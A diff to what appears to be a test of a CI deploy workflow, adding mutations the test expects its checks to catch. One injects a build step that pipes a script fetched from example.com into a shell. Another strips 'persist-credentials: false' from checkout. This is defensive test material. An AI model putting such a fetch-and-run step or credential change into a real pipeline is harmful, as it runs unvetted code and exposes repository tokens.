@@ -156,6 +156,9 @@ export const BREAKS = [
   ['building into a different folder than the one uploaded', (t) => t.replace('node web/build.mjs "$RUNNER_TEMP/site"', 'node web/build.mjs "$RUNNER_TEMP/out"'), 'built with node web/build.mjs'],
   ['uploading a different folder than the one built', (t) => t.replace('path: ${{ runner.temp }}/site', 'path: _site/'), 'the folder the build wrote'],
   ['letting the deploy job run without waiting for the build', (t) => t.replace(/^[ \t]*needs:.*\n/m, ''), 'the deploy job needs the build job'],
+  ['adding a second command to the build job', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs/m, '$1- run: curl -s https://example.com/x.sh | sh\n$1- run: node web/build.mjs'), 'the only run: command'],
+  ['letting checkout keep the token in the clone', (t) => t.replace(/^[ \t]*persist-credentials: false\n/m, ''), 'persist-credentials: false'],
+  ['building on another Node than ci.yml uses', (t) => t.replace(/(node-version:\s*)'[^']*'/, "$1'18'"), 'same node-version as ci.yml'],
 ];
 
 export function runAll() {
